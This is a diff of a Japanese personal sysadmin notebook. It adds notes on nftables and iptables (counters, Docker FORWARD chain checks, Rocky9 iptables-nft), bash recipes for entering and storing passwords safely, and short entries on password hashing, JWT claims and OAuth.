@@ -126,6 +126,7 @@ IPアドレス: #keyword:
             VRRP などを使わない場合よりは早いらしい  #search: VIP update time
 firewalld:  #// ファイアー ウォール 機能。CentOS8 Linux の標準。使えるのは CentOS7～。iptables の filter テーブル
 nftables: #keyword: nftables,  nf_tables  #// NAT 機能。CentOS8 Linux の標準。nftコマンド  #ref: https://wiki.nftables.org/wiki-nftables/index.php/Main_Page
+    概要図:  #search: nftables figure
     手順:
         表示: |  #keyword: sudo nft list ruleset  #// 現在の設定を表示します。サーバー側（リクエストを受ける側）で実行します。現在の設定はカーネルのメモリー内にあります
             sudo nft -a list ruleset    #// -a オプションは # handle ____ も表示します。nft のすぐ右に書く必要があります。handle の番号はソートされていないこともあります
@@ -216,7 +217,7 @@ nftables: #keyword: nftables,  nf_tables  #// NAT 機能。CentOS8 Linux の標�
                             (外部からリクエスト) → prerouting → input → (プロセス) → output → postrouting → (外部へレスポンスまたは転送)
                         フォワーディングする場合:
                             (外部) → prerouting → forward → postrouting → (外部)
-                    構成図: |
+                    構成図: | #keyword: nftables figure
                         |           ┌-------------------------------┐
                                     │       外部ネットワーク        │
                                     └--------------┬---------------┘
@@ -348,17 +349,27 @@ nftables: #keyword: nftables,  nf_tables  #// NAT 機能。CentOS8 Linux の標�
             reject が増えたルールを探します:
                 sudo nft -a list ruleset | grep -E "[1-9][[0-9]* reject"
         特定のルールにマッチしたかどうかを確認します:
-            特定のルールの 1つ前に、カウンターを挿入します:  #// 特定のルールに到達しない可能性があるため
-                sudo nft -a list ruleset
-                sudo nft insert rule  inet filter AllowFromRepositoryClient  handle 27  tcp dport 8087  counter  comment "MARK"
-                    #template__: nft insert rule  __Table__ __Chain__  handle __HandleNumer__  tcp dport __Port__  counter  comment "MARK"
-            通信します:
-                curl など
-            特定のルールと、1つ前のルールのカウンターを確認します:
-            挿入したカウンターを削除します: |  #// 元に戻します
-                sudo nft -a list ruleset | grep MARK
-                    #// ハンドル番号を確認します
-                sudo nft delete rule  inet filter AllowFromRepositoryClient  handle __Handle__
+            基本:
+                特定のルールの 1つ前に、カウンターを挿入します:  #// 特定のルールに到達しない可能性があるため
+                    sudo nft -a list ruleset
+                    sudo nft insert rule  inet filter AllowFromRepositoryClient  handle 27  tcp dport 8087  counter  comment "MARK"
+                        #template__: nft insert rule  __Table__ __Chain__  handle __HandleNumer__  tcp dport __Port__  counter  comment "MARK"
+                通信します:
+                    curl など
+                特定のルールと、1つ前のルールのカウンターを確認します:
+                挿入したカウンターを削除します: |  #// 元に戻します
+                    sudo nft -a list ruleset | grep MARK
+                        #// ハンドル番号を確認します
+                    sudo nft delete rule  inet filter AllowFromRepositoryClient  handle __Handle__
+            コンテナー間通信:
+                概要:
+                    同じネットワークに繋いだ新規の使い捨てのコンテナから、接続先のホスト名とポートへ接続を試み、
+                    その前後で Docker が動いているマシンの nftables の FORWARD チェーンを表示して、カウンターが増えたかを見ています。
+                    Docker ホストの nftables の FORWARD チェーン は、コンテナー間の通信をフィルタリングします。
+                コマンド:
+                    sudo nft  -a  list table ip filter
+                    docker run --rm  --network __NetworkName__  busybox  nc  -w 5  __ServerName__  __ServerPort__
+                    sudo nft  -a  list table ip filter
         （未確認）カウンターをリセットします:  #// できていません
             $ sudo nft list tables
             table inet filter
@@ -391,7 +402,8 @@ nftables: #keyword: nftables,  nf_tables  #// NAT 機能。CentOS8 Linux の標�
                     tcp dport 8087 meta nftrace set 1 # handle __Handle__
                 sudo nft delete rule  inet filter Input  handle __Handle__
         その他:  #search: iptables trouble
-iptables:  #keyword:  #// Rocky8, CentOS7 Linux の標準。ファイアー ウォール 機能 と NAT 機能。CentOS8 では firewalld, nftables（nftコマンド）が標準
+iptables:  #keyword:  #// Rocky8, CentOS7 Linux の標準。Rocky9 でも使えます。ファイアー ウォール 機能 と NAT 機能。CentOS8 では firewalld, nftables（nftコマンド）が標準
+    概要:  #search: iptables filter
     関連:
         CentOS8:
             ファイアー ウォール 機能:  #search: firewalld
@@ -402,6 +414,11 @@ iptables:  #keyword:  #// Rocky8, CentOS7 Linux の標準。ファイアー ウ�
         #ref: https://linuxjm.osdn.jp/html/iptables/man8/iptables-extensions.8.html
         #ref: http://web.mit.edu/rhel-doc/4/RH-DOCS/rhel-sg-ja-4/s1-fireall-ipt-act.html
     手順:
+        Rocky9 での動き:
+            iptables-nft:
+                Rocky9 の iptables コマンドの実体は iptables-nft コマンドです。
+                iptables の記法で書かれたルールを nftables のルールに変換して格納し、読むときは逆に変換して表示します。
+            iptables-legacy:
         表示:  #// 現在の設定を表示します。現在の設定はカーネルのメモリー内にあります
             IPv4:
                 現在の設定一覧:  #keyword: iptables setting
@@ -415,6 +432,12 @@ iptables:  #keyword:  #// Rocky8, CentOS7 Linux の標準。ファイアー ウ�
             iptables を表示して比較します:
                 sudo iptables -S  |  tee ~/_iptables
                 diff  ~/_iptables  /etc/iptables/v0.iptables  #// ファイル名は編集してください
+            ルールと、ルールにマッチした通信量を一覧表示します: #keyword: iptables -nvL
+                $ sudo iptables -nvL  FORWARD
+                    Chain FORWARD (policy ACCEPT 0 packets, 0 bytes)
+                    pkts bytes target        prot opt in  out  source      destination
+                    319 19140 DOCKER-USER     all  --  *   *    0.0.0.0/0   0.0.0.0/0
+                    319 19140 DOCKER-FORWARD  all  --  *   *    0.0.0.0/0   0.0.0.0/0
         編集:
             行ごとのコマンドで編集する場合:  #keyword: edit iptables
                 バックアップします: #keyword: iptables-save,  iptables back up export  #// エクスポート
@@ -469,109 +492,112 @@ iptables:  #keyword:  #// Rocky8, CentOS7 Linux の標準。ファイアー ウ�
                 上のほうにある ACCEPT のルールにマッチするため ACCEPT になります。
                 下のほうにある REJECT のルールにもマッチしますが判定には使われません。
             ルール: #search: iptables options
-    コマンド:  #// 
+    コマンド:  #//
         iptables コマンド:  #ref: https://man7.org/linux/man-pages/man8/iptables.8.html
-            サンプル1:
-                iptables コマンド:
-                    iptables  -A INPUT --source 192.168.111.222/255.255.255.255  -m comment --comment "__Comment__"  -j ACCEPT
-                iptables の内容:
-                    -A INPUT --source 192.168.111.222/255.255.255.255  -m comment --comment "__Comment__"  -j ACCEPT
-            サンプル2:
-                iptables コマンド:
-                    iptables  -A INPUT -p tcp --dport 443  -j ACCEPT
-                iptables の内容:
-                    -A INPUT -p tcp --dport 443  -j ACCEPT
-            local ループバックを開きます:  #keyword: iptables local loop back,  localhost iptables
-                127.0.0.0, ! -i lo:  #search: iptables !
-                    iptables  -A INPUT -s 127.0.0.0/8 ! -i lo -j DROP
-                    iptables  -A INPUT -d 127.0.0.0/8 ! -i lo -j DROP
-                127.0.0.0:
-                    iptables  -A INPUT -d 127.0.0.0/8 -j ACCEPT
-            オプション: #keyword: iptables options  #ref: https://man7.org/linux/man-pages/man8/iptables.8.html
-                save 形式ファイルとほぼ同じです:  #search: iptables format
-                -t, --table: 設定するテーブルの種類。省略すると filter。指定できる値は filter, nat, mangle, raw  #search: iptables concepts
-                -A, --append:  #// 選択されたチェーンの最後に 1 つ以上のルールを追加します。1つもチェーンが無いときは ACCEPT
-                    -A __Chain__ __Options__
-                    #search: iptables example (1)
-                    #search: iptables INPUT
-                -I, --insert:
-                    -   -I __Chain__ __Options__  #// 最初（上）に追加します。ただし OUTPUT はすべての INPUT の下に表示されます
-                    -   -I __Chain__ __Number__ __Options__  #keyword: iptables __Number__  #// 最も上（優先）の __Number__ は 1 です
-                -D, --delete:  #// ルールを削除します
-                    -   -D __Chain__ __Options__
-                    -   -D __Chain__ __Number__
-                -F, --flush:   #// ルールをすべて削除します
-                    サンプル: sudo iptables -t nat -F
-                    nat テーブルの完全削除ができない:
-                        コマンド:  #// 完全削除と同じ状態になります
-                            sudo iptables --table nat --flush
-                            sudo iptables --table nat --delete-chain
-                            sudo iptables --table nat --policy PREROUTING ACCEPT
-                            sudo iptables --table nat --policy INPUT ACCEPT
-                            sudo iptables --table nat --policy OUTPUT ACCEPT
-                            sudo iptables --table nat --policy POSTROUTING ACCEPT
-                        しかし、iptables-save コマンドでは nat テーブルが表示されます: |
-                            $ sudo iptables-save
-                            *nat
-                            :PREROUTING ACCEPT [0:0]
-                            :INPUT ACCEPT [0:0]
-                            :OUTPUT ACCEPT [0:0]
-                            :POSTROUTING ACCEPT [0:0]
-                            COMMIT
-                        #// 消すことはできないようです
-                -C, --check:  #// ルールが存在するかどうかを終了コードで返します
-                    -C __Chain__ __Options__
-                -s, --source:  #// 受信するときの送信元 IP アドレス/サブネット マスク
-                    例:
-                        -   --source 192.168.100.111/24
-                        -   -s 192.168.100.111/255.255.255.0
-                        #// DNS で解決できる名前は非推奨
-                    INPUT チェーンに設定する場合: リクエスト元の相手
-                    OUTPUT チェーンに設定する場合: localhost の NIC にマッピングされた IP アドレス
-                    まとめて指定する場合:  #search: iptables addrtype
-                -d. --destination:  #// 送信するときの送信先 IP アドレス/サブネット マスク
-                    INPUT チェーンに設定する場合: localhost の NIC にマッピングされた IP アドレス
-                    OUTPUT チェーンに設定する場合: 返信相手
-                    まとめて指定する場合:  #search: iptables addrtype
-                --dport: ポート番号（サーバー側）
-                    iptables -A INPUT -s 192.168.1.100 -p tcp --dport 22 -j DROP
-                    #// -p tcp の右に書くこと
-                -p, --protocol: 設定対象となるプロトコル
-                -i, --in-interface: 設定対象となる入力の NIC。末尾に + を付けるとワイルドカードになります。NIC の名前は ip addr コマンドで表示されます
-                -o, --out-interface: 設定対象となる出力の NIC。末尾に + を付けるとワイルドカードになります。NIC の名前は ip addr コマンドで表示されます
-                -j, --jump: #keyword: iptables -j  #// マッチした場合にどうするか。例 --jump DROP
-                    DROP: 破棄します
-                    ACCEPT: 通過させます
-                    RETURN: パケットを現在のチェーンから呼び出し元のチェーンに戻す特別なアクションです。
-                        -A DOCKER -i docker0 -j RETURN
-                    SNAT:  #// LAN ⇒ 外部 にリクエストするときに静的に変換します
-                        -j SNAT --to-source 200.40.9.180: (LAN) ⇒ 200.40.9.180（public) 
-                        #search: SNAT
-                    DNAT:  #// 外部 ⇒ LAN にリクエストされたときに静的に変換します
-                        -j DNAT --to-destination 200.20.2.110: 200.20.2.110（public) ⇒ (LAN)
-                    MASQUERADE:  #// 動的な NAT (SNAT, DNAT)
-                    LOG: 通信ログに記録します
-                --reject-with:
-                    --reject-with icmp-host-prohibited: reject したときに icmp-host-prohibited つまり ICMPポート到達不能(タイプ3、コード3)を送り返します。
-                (!): #keyword: iptables !  #// 指定したもの以外が設定対象になります。括弧は不要です（括弧は YAML の都合）
-                    ! -i lo: ローカル ループバック の NIC 以外
-                -m, --match: #// 拡張モジュール  #ref: https://linuxjm.osdn.jp/html/iptables/man8/iptables-extensions.8.html
-                    -m comment:  #// comment モジュール
-                        -m comment --comment "__Comment__" 
-                    -m addrtype: #keyword: iptables addrtype  #// まとめてアドレスを指定します
-                        --dst-type:  #// 設定対象となる送信先 IP アドレス の種類。
-                            LOCAL: #// -m addrtype --dst-type LOCAL を指定すると、ローカルに来るすべてのアドレスが設定対象になります
-                                #// ループバックアドレス、プライベートアドレス、公開アドレスなど
-                    -m icmp:
-                        -m icmp ! --icmp-type 13
-                    -m hashlimit:  #// hashlimit モジュール
-                        —hashlimit-name:
-                        —hashlimit-htable-expire:
-                -v: ルール別のパケット数とバイト数表示
-            INPUT, FORWARD, OUTPUT, PREROUTING, POSTROUTING チェーン:  #search: iptables concepts
-            行ごとのコマンドで編集する場合:
-                #search: edit iptables    
-                #search: iptables options    
+            編集:
+                サンプル1:
+                    iptables コマンド:
+                        iptables  -A INPUT --source 192.168.111.222/255.255.255.255  -m comment --comment "__Comment__"  -j ACCEPT
+                    iptables の内容:
+                        -A INPUT --source 192.168.111.222/255.255.255.255  -m comment --comment "__Comment__"  -j ACCEPT
+                サンプル2:
+                    iptables コマンド:
+                        iptables  -A INPUT -p tcp --dport 443  -j ACCEPT
+                    iptables の内容:
+                        -A INPUT -p tcp --dport 443  -j ACCEPT
+                local ループバックを開きます:  #keyword: iptables local loop back,  localhost iptables
+                    127.0.0.0, ! -i lo:  #search: iptables !
+                        iptables  -A INPUT -s 127.0.0.0/8 ! -i lo -j DROP
+                        iptables  -A INPUT -d 127.0.0.0/8 ! -i lo -j DROP
+                    127.0.0.0:
+                        iptables  -A INPUT -d 127.0.0.0/8 -j ACCEPT
+                オプション: #keyword: iptables options  #ref: https://man7.org/linux/man-pages/man8/iptables.8.html
+                    save 形式ファイルとほぼ同じです:  #search: iptables format
+                    -t, --table: 設定するテーブルの種類。省略すると filter。指定できる値は filter, nat, mangle, raw  #search: iptables concepts
+                    -A, --append:  #// 選択されたチェーンの最後に 1 つ以上のルールを追加します。1つもチェーンが無いときは ACCEPT
+                        -A __Chain__ __Options__
+                        #search: iptables example (1)
+                        #search: iptables INPUT
+                    -I, --insert:
+                        -   -I __Chain__ __Options__  #// 最初（上）に追加します。ただし OUTPUT はすべての INPUT の下に表示されます
+                        -   -I __Chain__ __Number__ __Options__  #keyword: iptables __Number__  #// 最も上（優先）の __Number__ は 1 です
+                    -D, --delete:  #// ルールを削除します
+                        -   -D __Chain__ __Options__
+                        -   -D __Chain__ __Number__
+                    -F, --flush:   #// ルールをすべて削除します
+                        サンプル: sudo iptables -t nat -F
+                        nat テーブルの完全削除ができない:
+                            コマンド:  #// 完全削除と同じ状態になります
+                                sudo iptables --table nat --flush
+                                sudo iptables --table nat --delete-chain
+                                sudo iptables --table nat --policy PREROUTING ACCEPT
+                                sudo iptables --table nat --policy INPUT ACCEPT
+                                sudo iptables --table nat --policy OUTPUT ACCEPT
+                                sudo iptables --table nat --policy POSTROUTING ACCEPT
+                            しかし、iptables-save コマンドでは nat テーブルが表示されます: |
+                                $ sudo iptables-save
+                                *nat
+                                :PREROUTING ACCEPT [0:0]
+                                :INPUT ACCEPT [0:0]
+                                :OUTPUT ACCEPT [0:0]
+                                :POSTROUTING ACCEPT [0:0]
+                                COMMIT
+                            #// 消すことはできないようです
+                    -C, --check:  #// ルールが存在するかどうかを終了コードで返します
+                        -C __Chain__ __Options__
+                    -s, --source:  #// 受信するときの送信元 IP アドレス/サブネット マスク
+                        例:
+                            -   --source 192.168.100.111/24
+                            -   -s 192.168.100.111/255.255.255.0
+                            #// DNS で解決できる名前は非推奨
+                        INPUT チェーンに設定する場合: リクエスト元の相手
+                        OUTPUT チェーンに設定する場合: localhost の NIC にマッピングされた IP アドレス
+                        まとめて指定する場合:  #search: iptables addrtype
+                    -d. --destination:  #// 送信するときの送信先 IP アドレス/サブネット マスク
+                        INPUT チェーンに設定する場合: localhost の NIC にマッピングされた IP アドレス
+                        OUTPUT チェーンに設定する場合: 返信相手
+                        まとめて指定する場合:  #search: iptables addrtype
+                    --dport: ポート番号（サーバー側）
+                        iptables -A INPUT -s 192.168.1.100 -p tcp --dport 22 -j DROP
+                        #// -p tcp の右に書くこと
+                    -p, --protocol: 設定対象となるプロトコル
+                    -i, --in-interface: 設定対象となる入力の NIC。末尾に + を付けるとワイルドカードになります。NIC の名前は ip addr コマンドで表示されます
+                    -o, --out-interface: 設定対象となる出力の NIC。末尾に + を付けるとワイルドカードになります。NIC の名前は ip addr コマンドで表示されます
+                    -j, --jump: #keyword: iptables -j  #// マッチした場合にどうするか。例 --jump DROP
+                        DROP: 破棄します
+                        ACCEPT: 通過させます
+                        RETURN: パケットを現在のチェーンから呼び出し元のチェーンに戻す特別なアクションです。
+                            -A DOCKER -i docker0 -j RETURN
+                        SNAT:  #// LAN ⇒ 外部 にリクエストするときに静的に変換します
+                            -j SNAT --to-source 200.40.9.180: (LAN) ⇒ 200.40.9.180（public) 
+                            #search: SNAT
+                        DNAT:  #// 外部 ⇒ LAN にリクエストされたときに静的に変換します
+                            -j DNAT --to-destination 200.20.2.110: 200.20.2.110（public) ⇒ (LAN)
+                        MASQUERADE:  #// 動的な NAT (SNAT, DNAT)
+                        LOG: 通信ログに記録します
+                    --reject-with:
+                        --reject-with icmp-host-prohibited: reject したときに icmp-host-prohibited つまり ICMPポート到達不能(タイプ3、コード3)を送り返します。
+                    (!): #keyword: iptables !  #// 指定したもの以外が設定対象になります。括弧は不要です（括弧は YAML の都合）
+                        ! -i lo: ローカル ループバック の NIC 以外
+                    -m, --match: #// 拡張モジュール  #ref: https://linuxjm.osdn.jp/html/iptables/man8/iptables-extensions.8.html
+                        -m comment:  #// comment モジュール
+                            -m comment --comment "__Comment__" 
+                        -m addrtype: #keyword: iptables addrtype  #// まとめてアドレスを指定します
+                            --dst-type:  #// 設定対象となる送信先 IP アドレス の種類。
+                                LOCAL: #// -m addrtype --dst-type LOCAL を指定すると、ローカルに来るすべてのアドレスが設定対象になります
+                                    #// ループバックアドレス、プライベートアドレス、公開アドレスなど
+                        -m icmp:
+                            -m icmp ! --icmp-type 13
+                        -m hashlimit:  #// hashlimit モジュール
+                            —hashlimit-name:
+                            —hashlimit-htable-expire:
+                    -v: ルール別のパケット数とバイト数表示
+                INPUT, FORWARD, OUTPUT, PREROUTING, POSTROUTING チェーン:  #search: iptables concepts
+                行ごとのコマンドで編集する場合:
+                    #search: edit iptables    
+                    #search: iptables options    
+            表示:
+                $ sudo iptables  -nvL  FORWARD  #search: iptables -nvL
         iptables-save コマンド:
             永続化します:  #search: iptables-save persistent
             エクスポートします:  #search: export iptables
@@ -582,7 +608,8 @@ iptables:  #keyword:  #// Rocky8, CentOS7 Linux の標準。ファイアー ウ�
             filter テーブル: #keyword: iptables filter
                 INPUT チェーン: #keyword: iptables INPUT,  iptables __Chain__  #// ローカルプロセスに入る前に実行される受信するパケット（インバウンド）を許可したり拒否したりするチェイン
                     -A INPUT --source __SourceAddress__/__SubNetMask__  -m comment --comment "__Comment__"  -j __AcceptOrDrop__
-                FORWARD チェーン: #keyword: iptables FORWARD  #// 転送するパケットを許可したり拒否したりするチェイン
+                FORWARD チェーン: #keyword: iptables FORWARD  #// 転送するパケット（自ホストが処理しないパケット）を許可したり拒否したりするチェイン
+                    関連 >> DOCKER-FORWARD チェーン:
                 OUTPUT チェーン: #keyword: iptables OUTPUT  #// ローカルプロセスから出た後に実行される送信するパケット（アウトバウンド）を許可したり拒否したりするチェイン
             nat テーブル: #keyword: iptables nat  #// 一度 nat テーブルが作られると iptables-save の出力から nat テーブルの表示を無くすことはできません
                 OUTPUT チェーン:
@@ -1497,19 +1524,16 @@ MIME type, メディア タイプ:  #keyword:  #ref: https://developer.mozilla.o
     認証, パスワード: #keyword: Authentication
         パスワード: #keyword: password
             入力:  #keyword: input password  #search: secret
-                起動時にユーザーに入力させます: #keyword: input password at the start
-                    #ref: ${typrm_files}/ref/Network-AI.yaml#label: client password from AI
-                    暗号化ファイルを複合化します:  #search: encrypted passwords file
-                自動入力:  #// .env ファイルなどに保存します  #search: save password
-                シェルの環境変数に設定します:
-                    bash の場合: |
-                            read -rs -p "Enter password: "  PASSWORD
-                            echo  ""  #// "read" command does not echo LF
+                環境変数に設定します:  #// シェルの環境変数に設定します。 スクリプトに渡すときは、スクリプト固有の設定方法も必要です
+                    bash の場合: |  #focus: Password
+                            Password=""  &&  read -rs -p "Enter password: "  Password  &&  echo  "(length=${#Password})"
                                 #// パスワードを入力します。-s オプションによりパスワードは表示されません
-                                #// 上記の場合、環境変数 PASSWORD にパスワードを代入します。
+                                #// 上記の場合、環境変数 Password にパスワードを代入します。
                                 #// 古い Korn シェル（bash シェルではない）では -s オプションは ヒストリー・ファイルに保存してしまうので注意
                                 #// -p オプションによりユーザーが値を入力します
-                            __CryptCommand__ "${PASSWORD}"
+                            printf '%s'  "${Password}"  |  cksum
+                                #// チェックサムを表示します  #search: cksum
+                            __CryptCommand__ "${Password}"
                         #ref: ${typrm_files}/ref/Network-AI.yaml#client password from AI
                     zsh の場合: |
                             read -rs "?Enter password: " PASSWORD
@@ -1549,11 +1573,24 @@ MIME type, メディア タイプ:  #keyword:  #ref: https://developer.mozilla.o
                         unset  MyPassword
                 ファイルに出力します: #keyword: make password file
                     場所:  #search: password store path
-                    bash の場合: |
-                        PasswordFile=~/.secret/____
-                        read -rs -p "Enter password: "  _x  &&  echo "${_x}" > ${PasswordFile};  unset  _x  #search: make password file
-                        chmod 600  ${PasswordFile}
-                        unset  PasswordFile
+                    bash の場合: |  #// パスワードの末尾に改行を入れません（printf）。カッコは必ず書いてください  #search: bash sub shell
+                        PasswordFile="${HOME}/.secret/____"
+                        ( read -rs -p "Enter password: "  Pass  &&  echo "(length=${#Pass})"  &&  umask 077  &&  printf '%s' "${Pass}" > "${PasswordFile}" )  #search: make password file
+                        printf '%s'  "$( cat  "${PasswordFile}" )"  |  cksum
+                            #// 出力の書式は __CheckSum__ __Size__
+                            #// cksum  "${PasswordFile}"  では、改行の有無で結果が変わってしまいます
+                        ls -l  "${PasswordFile}"    #// 無くてもよい
+                    $( cat ____ ):  #// ファイルの中の末尾に改行があっても、展開した文字列に改行は入りません
+                        auth="oauth2:$( cat ~/.secret/____ )@"
+                    複数行: #keyword: tee edit password  #// 入力する内容を echo 出力しないで、複数行の内容をファイルに保存します
+                        -   edit="__FileContainingSecrets__"
+                        -   stty -echo  &&  tee  "${edit}"  > /dev/null  ;  stty echo
+                        -       （マウスを右クリック） #// 貼り付け
+                        -       Ctrl + D キー #// tee のプロセスを終了
+                起動時にユーザーに入力させます: #keyword: input password at the start  #// 長時間かかるスクリプトを起動するときに、スクリプト内で使うパスワードを入力します
+                    #ref: ${typrm_files}/ref/Network-AI.yaml#label: client password from AI
+                    暗号化ファイルを複合化します:  #search: encrypted passwords file
+                自動入力:  #// .env ファイルなどに保存します  #search: save password
                 ユーザーへ初期パスワードを渡すとき:  #search: 初期パスワード発行
                 #search: パスワード漏洩リスク
             環境変数:  #keyword: secret environment
@@ -1563,10 +1600,12 @@ MIME type, メディア タイプ:  #keyword:  #ref: https://developer.mozilla.o
             保存: #keyword: save password
                 （参考）:  #search: secrets
                 クライアント: #keyword: client password  #// プロセスが何かのクライアントとして動くときのパスワードを指定します。
-                    注意: スクリプトの中にパスワードを平文で保存しないようにしてください
+                    注意: スクリプトの中にパスワードを平文で保存しないようにしてください  #keyword: password 平文
                     Linux パスワード:  #search: Linux password
                     パスワードの指定方法:  #search: input password  #search: secret
+                    パスワード ハッシュ化の効果:  #search: database secret
                 ファイル >> シークレット, .env: #keyword: password store path  #search: bash .env  #// クライアントからサーバーにアクセスするときのパスワードのファイル
+                    サーバーに置くシークレットの保護: #search: server secret
                     暗号化ファイル: #keyword: encrypted passwords file
                         処理に必要なパスワードや API キー を集めたものを、
                         7-zip などで暗号化ファイルにまとめて保存したもの。
@@ -1597,9 +1636,14 @@ MIME type, メディア タイプ:  #keyword:  #ref: https://developer.mozilla.o
                     #ref: ${typrm_files}/ref/Linux-AI.yaml#label: password variable
                     #search: debug password
                 サーバー:  #// クライアントのパスワードを認証するときに使うデータをサーバーに保存します
+                    #↓ API キー
+                    サーバーに置くシークレットの保護: #keyword: server secret  #ref: ${typrm_files}/ref/Network/Protecting_server_secrets.html
+                        #search: API キー
+                        #search: systemd host key
                     クラウドに設定する場合: #keyword: cloud secret
                         #// 正規の多くのクラウドの WebUI に設定する環境変数は暗号化されています
                         GitLab CI/CD 環境変数:
+                    #↓ ユーザー パスワード
                     ファイルやデータベースに保存する場合: #keyword: database secret
                         注意: スクリプトの中にパスワードを平文で保存しないようにしてください
                         概要: パスワードにソルトやハッシュを加えてハッシュ関数に何度も渡した出力値（ハッシュ）をレコードに保存します
@@ -1612,6 +1656,14 @@ MIME type, メディア タイプ:  #keyword:  #ref: https://developer.mozilla.o
                             ソルトとハッシュの文字を混ぜて保存すべき。
                         ペッパー: ハッシュ関数に渡すパスワードに繋げるランダムな文字列。テーブルのパスワードに相当する  #keyword:
                         ストレッチング: ハッシュ関数を繰り返し実行すること  #keyword:
+                        パスワード ハッシュ化の効果:
+                            #↓ 効果あり
+                            アカウントのパスワードを守る:
+                            他のサービスでの使い回しを守る:
+                            このサービスへのなりすましを防ぐ:
+                            #↓ 効果なし
+                            動作中のサーバーに侵入された場合: ログインのたびにサーバーは平文を受け取るので、侵入者はそれを盗み見られます。
+                            DB に書き込める侵入者: 他人のハッシュを、自分の知っているパスワードのハッシュに書き換えられます。
                         Node.js: #search: Node.js crypto hash
                         参考: #ref: https://twitter.com/Ts_Neko/status/1461097717770461194?s=20
                 USB メモリー:
@@ -1626,9 +1678,11 @@ MIME type, メディア タイプ:  #keyword:  #ref: https://developer.mozilla.o
                     #ref: https://x.com/oryzae1824/status/1873609032197722462
                 パスワード漏洩リスク:  #search: パスワード漏洩リスク
                 Secret Zero 問題:  #search: Secret Zero Problem
-            パスワードの条件, 初期パスワード発行: #keyword:  #// ユーザーが設定できるパスワードの条件
-                #ref: https://www.ipa.go.jp/files/000017316.pdf#page=57
-                ふりがなを付ける, 0とOの両方の可能性をなくす（Oは使わない）, 糊付けした折りたたみハガキを使う
+            生成 >> パスワードの条件, 初期パスワード発行: #keyword:  #// ユーザーが設定できるパスワードの条件
+                生成ツール:  #keyword: password generator  #ref: ${typrm_files}/ref/Network/Password_generator.html
+                条件:
+                    #ref: https://www.ipa.go.jp/files/000017316.pdf#page=57
+                    ふりがなを付ける, 0とOの両方の可能性をなくす（Oは使わない）, 糊付けした折りたたみハガキを使う
             ワンタイム パスワード: #keyword:  #// 一度認証したら無効になります
             ワンタイム URL:
                 テキストやファイルを一同だけ見せる
@@ -2022,7 +2076,7 @@ MIME type, メディア タイプ:  #keyword:  #ref: https://developer.mozilla.o
                                 [ expired] ...
                         対処:
                             期限を更新します  #search: extend GPG
-        トークン: 
+        トークン:
             概要: パスワードを確認してから発行される。ユーザーの認証のみ
             アクセス トークン: #keyword:  #// サービスのセッションに与えられる ID とランダム値を含むハッシュ値
             ~/.netrc ファイル: #keyword:
@@ -2054,13 +2108,22 @@ MIME type, メディア タイプ:  #keyword:  #ref: https://developer.mozilla.o
                 トークンはクライアントの端末に保存される。
                 トークンはブラウザに保存する必要がないため、CLI などブラウザを使用しないアプリケーションにも使うことができます。
             アクセス トークン とセッションID:  #ref: https://yassanabc.com/2021/07/21/【認証】トークンベースとセッションベースの違/
-            JWT: #keyword:  #//「ジョット」
-                構造: #// ヘッダ.ペイロード.署名 の文字列
+            JWT, RFC 7519: #keyword:  #//「ジョット」
+                構造, 内容: #keyword: JWT structure  #// ヘッダ.ペイロード.署名 の文字列
                     JWTヘッダ:  #// Base64Url エンコード
                         alg: 署名アルゴリズム
                         typ: トークンの種類
-                    JWTペイロード:  #// Base64Url エンコード
-                        クレーム(claim): #// JWT が送る情報。ユーザー名、権限など。RFC7519
+                    JWTペイロード:  #// 署名の対象となる本文。クレームの内容に署名します。 発行者、対象者、期限など。 Base64Url エンコード
+                        クレーム(claim): #keyword: JWT claim  #glossary: JWT  #// JWT が送る情報。ペイロードにあります。ユーザー名、権限など。RFC7519
+                            #↓ キー
+                            iss, issuer:      #// 誰が発行したか
+                            sub, subject:     #// 誰についての主張か
+                            aud, audience:    #// 誰宛か。宛先が違えば受け取った側は拒否する
+                            exp, expiration:  #// いつまで有効か。過ぎたら拒否される
+                            nbf, not before:  #// いつから有効か
+                            iat, issued at:   #// 発行時刻
+                            jti, JWT ID:      #// 使い回し検出用の一意な ID
+                            #↓ 種類
                             予約済みクレーム:
                             パブリック クレーム:
                             プライベート クレーム:
@@ -2069,6 +2132,8 @@ MIME type, メディア タイプ:  #keyword:  #ref: https://developer.mozilla.o
                     署名:
                         秘密鍵で暗号化された署名
                         base64Url(HMACSHA256( base64Url(header) + "." + base64Url(payload), secret_key))
+                    （証明するもの）:  #search: 署名 証明内容
+                    （暗号化）: 別途必要
                 手順:  #ref: typrm-imagees/2023/JWT認証.png
                     ログイン: クライアントの端末で、ユーザー名、パスワードを入力し、サーバーに暗号化して送信します
                     認証と発行: サーバーがユーザーを認証したら、JWT を発行して返送します。その JWT はサーバーが持つ秘密鍵で暗号化されています。JWT はサーバーに保存しても構いません
@@ -2078,6 +2143,10 @@ MIME type, メディア タイプ:  #keyword:  #ref: https://developer.mozilla.o
                         #ref: https://learn.microsoft.com/ja-jp/azure/active-directory/develop/access-tokens
                 CLI:  #ref: https://github.com/mike-engel/jwt-cli
                 #ref: https://unit42.paloaltonetworks.jp/jsonwebtoken-vulnerability-cve-2022-23529/
+            OAuth: #keyword:
+                構成:
+                    クライアント識別子: #keyword:
+                        サーバーに登録をしたときのクライアントであることを表します
             OIDC, OpenID Connect: #keyword:  #// 複数のサイトに対する認証および承認するためのプロセスの標準
                 _: 複数のアプリにアクセスするために 1 つのユーザー名とパスワードで 1 回サインインするだけで済みます。
                     #ref: https://www.microsoft.com/ja-jp/security/business/security-101/what-is-openid-connect-oidc
@@ -2109,7 +2178,7 @@ MIME type, メディア タイプ:  #keyword:  #ref: https://developer.mozilla.o
                 #ref: http://pentan.info/php/session_gc.html
         API キー: #keyword:
             概要: API 提供者が発行するハッシュ値。ユーザーを識別し、有効なユーザーではないときは API が使えません。
-            管理方法:  #search: client password
+            管理方法:  #search: save password
         ダーク パターン: #keyword: ダークパターン, 騙し 詐欺 ソーシャル エンジニアリング UI 悪意 パスワード 個人情報 分かりにくい 退会
             ユーザーが無意識に不利な行動を取るように設計された、悪意のあるデザイン
             #ref: https://gigazine.net/news/20240719-collection-of-dark-pattern/
@@ -2119,16 +2188,19 @@ MIME type, メディア タイプ:  #keyword:  #ref: https://developer.mozilla.o
         HTTP:  #search: OpenSSL
         Git:  #search: git authentication
     認可: #keyword: Authorization,  権限  #glossary:
-        #ref: ${typrm_files}/ref/Network/ACL_RBAC.html
-        ACL:  #// Access Control List
-        RBAC:  #// Role-based access control。ロール ベース アクセス 制御
+        #↓ 構成
+        ACL:  #// Access Control List  #ref: ${typrm_files}/ref/Network/ACL_RBAC.html
